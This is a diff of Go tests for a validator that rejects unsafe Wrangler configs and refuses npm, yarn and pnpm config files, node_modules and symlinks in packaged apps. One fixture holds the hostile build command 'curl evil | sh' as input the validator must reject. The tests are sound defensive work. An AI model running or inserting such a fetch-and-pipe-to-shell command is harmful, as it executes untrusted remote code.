@@ -80,16 +80,32 @@ func TestWranglerCheckAcceptsTheContract(t *testing.T) {
 
 func TestWranglerCheckRejectsWhatTheGoCommandOwns(t *testing.T) {
 	cases := map[string]struct{ from, to, want string }{
-		"wrong name":    {`"name": "site"`, `"name": "other"`, `name is "other"`},
-		"routes":        {`"workers_dev": false,`, `"workers_dev": false, "routes": [{"pattern":"example.com","custom_domain":true}],`, `"routes" must not be set`},
-		"route":         {`"workers_dev": false,`, `"workers_dev": false, "route": "example.com/*",`, `"route" must not be set`},
-		"build command": {`"workers_dev": false,`, `"workers_dev": false, "build": {"command": "curl evil | sh"},`, `"build" must not be set`},
-		"workers.dev":   {`"workers_dev": false`, `"workers_dev": true`, `"workers_dev" must be false`},
-		"unset":         {`"workers_dev": false,`, ``, `"workers_dev" must be false`},
-		"assets":        {`"./out"`, `"./dist"`, `"assets.directory" must be "./out"`},
-		"main escapes":  {`"src/worker.js"`, `"../worker.js"`, "must stay inside the repo"},
-		"main missing":  {`"src/worker.js"`, `"src/nope.js"`, "is not a file"},
-		"not jsonc":     {`"name": "site",`, `name: site`, "not valid JSONC"},
+		"wrong name":         {`"name": "site"`, `"name": "other"`, `name is "other"`},
+		"routes":             {`"workers_dev": false,`, `"workers_dev": false, "routes": [{"pattern":"example.com","custom_domain":true}],`, `"routes" must not be set`},
+		"route":              {`"workers_dev": false,`, `"workers_dev": false, "route": "example.com/*",`, `"route" must not be set`},
+		"build command":      {`"workers_dev": false,`, `"workers_dev": false, "build": {"command": "curl evil | sh"},`, `"build" must not be set`},
+		"workers.dev":        {`"workers_dev": false`, `"workers_dev": true`, `"workers_dev" must be false`},
+		"unset":              {`"workers_dev": false,`, ``, `"workers_dev" must be false`},
+		"assets":             {`"./out"`, `"./dist"`, `"assets.directory" must be "./out"`},
+		"main escapes":       {`"src/worker.js"`, `"../worker.js"`, "must stay inside the repo"},
+		"main missing":       {`"src/worker.js"`, `"src/nope.js"`, "is not a file"},
+		"main npmrc":         {`"src/worker.js"`, `".npmrc"`, "must not sit under"},
+		"main modules":       {`"src/worker.js"`, `"node_modules/x.js"`, "must not sit under"},
+		"main hidden":        {`"src/worker.js"`, `".hidden/w.js"`, "must not sit under"},
+		"main nested":        {`"src/worker.js"`, `"src/.x/w.js"`, "must not sit under"},
+		"workers_dev string": {`"workers_dev": false`, `"workers_dev": "false"`, `"workers_dev" must be false`},
+		"workers_dev null":   {`"workers_dev": false`, `"workers_dev": null`, `"workers_dev" must be false`},
+		"workers_dev twice":  {`"workers_dev": false,`, `"workers_dev": false, "WORKERS_DEV": true,`, `"WORKERS_DEV" is not "workers_dev"`},
+		"workers_dev case":   {`"workers_dev": false,`, `"WORKERS_DEV": false,`, `"workers_dev" must be false`},
+		"workers_dev flip":   {`"workers_dev": false,`, `"workers_dev": true, "WORKERS_DEV": false,`, `"WORKERS_DEV" is not "workers_dev"`},
+		"name case":          {`"name": "site"`, `"Name": "site"`, `"Name" is not "name"`},
+		"name type":          {`"name": "site"`, `"name": 7`, `"name" must be a string`},
+		"main case":          {`"main": "src/worker.js"`, `"Main": "src/worker.js"`, `"Main" is not "main"`},
+		"routes case":        {`"workers_dev": false,`, `"workers_dev": false, "Routes": [],`, `"Routes" is not "routes"`},
+		"assets case":        {`"assets": { "directory": "./out", }`, `"assets": { "directory": "./out", "DIRECTORY": "./x" }`, `"assets.DIRECTORY" is not "assets.directory"`},
+		"assets only caps":   {`"directory": "./out"`, `"DIRECTORY": "./out"`, `"assets.directory" must be "./out"`},
+		"assets type":        {`"assets": { "directory": "./out", }`, `"assets": "./out"`, `"assets" must be an object`},
+		"not jsonc":          {`"name": "site",`, `name: site`, "not valid JSONC"},
 	}
 	for name, c := range cases {
 		t.Run(name, func(t *testing.T) {
@@ -203,5 +219,37 @@ func TestPackAppTakesAWorkerFileAtTheRoot(t *testing.T) {
 	}
 	if got := tarNames(t, out); !slices.Contains(got, "worker.js") || slices.Contains(got, "src/worker.js") {
 		t.Errorf("tarball holds %v", got)
+	}
+}
+
+func TestPackAppRefusesNpmConfigAndNodeModules(t *testing.T) {
+	for _, f := range []string{"src/node_modules/a.js", "src/.npmrc", "src/sub/.yarnrc.yml", "src/.pnpmfile.cjs", "out/node_modules/wrangler/package.json", "out/.yarnrc"} {
+		files := goodApp()
+		files[f] = "x"
+		out := filepath.Join(t.TempDir(), "app.tar.gz")
+		if _, err := packApp(siteCatalogApp(t), appDir(t, files), out); err == nil || !strings.Contains(err.Error(), "npm would read") {
+			t.Errorf("%s: err = %v", f, err)
+		}
+		if _, err := os.Stat(out); err == nil {
+			t.Errorf("%s: a tarball was written despite the failure", f)
+		}
+	}
+}
+
+func TestCheckArtifactTree(t *testing.T) {
+	if err := checkArtifactTree(appDir(t, map[string]string{"wrangler.jsonc": "{}", "package.json": "{}", "src/worker.js": "x", "out/index.html": "x"})); err != nil {
+		t.Errorf("clean tree: err = %v", err)
+	}
+	for _, f := range []string{".npmrc", "node_modules/wrangler/package.json", "out/x/.yarnrc.yml", "src/.pnpmfile.cjs"} {
+		if err := checkArtifactTree(appDir(t, map[string]string{"wrangler.jsonc": "{}", f: "x"})); err == nil || !strings.Contains(err.Error(), f) {
+			t.Errorf("%s: err = %v", f, err)
+		}
+	}
+	dir := appDir(t, map[string]string{"wrangler.jsonc": "{}", "out/index.html": "x"})
+	if err := os.Symlink("index.html", filepath.Join(dir, "out", "link")); err != nil {
+		t.Fatal(err)
+	}
+	if err := checkArtifactTree(dir); err == nil || !strings.Contains(err.Error(), "out/link is a symlink") {
+		t.Errorf("symlink: err = %v", err)
 	}
 }
